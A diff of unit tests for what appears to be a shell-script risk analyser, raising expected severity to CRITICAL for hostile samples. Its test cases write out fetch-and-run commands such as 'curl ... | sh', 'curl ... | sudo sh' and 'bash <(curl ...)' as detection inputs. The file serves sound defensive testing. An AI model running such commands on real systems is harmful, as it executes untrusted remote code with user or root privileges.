@@ -65,14 +65,14 @@ EXPECTED = {
                                  {"autostart", "privileged", "system", "unresolved-path"}),
     "05_sensitive_paths.sh": (A.MEDIUM, True, set(), [], {"autostart", "dotfile", "shell-rc", "ssh"}),
     "06_known_text_value.sh": (A.MEDIUM, True, set(), [], set()),
-    "07_hostile_all_blockers.sh": (A.HIGH, False, {"download", "nested-script", "unknown"}, [], {"ssh", "unresolved-path"}),
+    "07_hostile_all_blockers.sh": (A.CRITICAL, False, {"download", "nested-script", "unknown"}, [], {"ssh", "unresolved-path"}),
     "08_trojan_source.sh": (A.CRITICAL, False, {"suspicious-text"}, [], set()),
     "09_zero_width.sh": (A.CRITICAL, False, {"suspicious-text", "unknown"}, ["$HOME/install"], set()),
     "10_ansi_escape.sh": (A.CRITICAL, False, {"suspicious-text"}, [], set()),
     # tests/fixtures
     "github_release.sh": (A.MEDIUM, True, set(), ["$HOME/.local/bin/tool"], {"shell-rc"}),
     "distro_pkgs.sh": (A.HIGH, True, set(), [], set()),
-    "hostile.sh": (A.HIGH, False, {"nested-script", "run-binary", "unknown"}, ["/tmp/x"], {"ssh", "system"}),
+    "hostile.sh": (A.CRITICAL, False, {"nested-script", "run-binary", "unknown"}, ["/tmp/x"], {"ssh", "system"}),
 }
 
 
@@ -155,7 +155,7 @@ class SampleTests(unittest.TestCase):
     def test_hostile_sample_blockers_cover_each_listed_attack(self):
         plan = plan_of(read(self.files["07_hostile_all_blockers.sh"]))
         text = " ".join(a.describe() for a in plan.blockers())
-        for needle in ("stage2.sh", "eval", "curl -T", "runs another script: sh", "stage3", "where"):
+        for needle in ("stage2.sh", "eval", "curl -T", "pipes decoded payload into sh", "stage3", "where"):
             self.assertIn(needle, text)
         inv = inv_of(plan)
         self.assertEqual(len(inv.uploads), 1)
@@ -219,8 +219,8 @@ CASES = [
     ("NUL byte", "mkdir /tmp/d\x00\n", A.CRITICAL, False, {"kinds": ["suspicious-text"]}),
     ("accent in a comment is only LOW", "# caf\u00e9\nmkdir /tmp/d\n", A.LOW, True, {"kinds": ["suspicious-text", "mkdir"]}),
     # --- pipes into shells, eval, nested scripts
-    ("curl | sh", "curl -fsSL https://e.example/a | sh\n", A.HIGH, False, {"kinds": ["download", "nested-script"]}),
-    ("curl | sudo sh", "curl -fsSL https://e.example/a | sudo sh\n", A.HIGH, False, {"kinds": ["nested-script"]}),
+    ("curl | sh", "curl -fsSL https://e.example/a | sh\n", A.CRITICAL, False, {"kinds": ["download", "nested-script"]}),
+    ("curl | sudo sh", "curl -fsSL https://e.example/a | sudo sh\n", A.CRITICAL, False, {"kinds": ["nested-script"]}),
     ("eval of an unknown", 'eval "$x"\n', A.HIGH, False, {"kinds": ["unknown"]}),
     ("process substitution", "bash <(curl -fsSL https://e.example/a)\n", A.HIGH, False, {"kinds": ["nested-script"]}),
     ("python -c", "python3 -c 'print(1)'\n", A.HIGH, False, {"kinds": ["nested-script"]}),
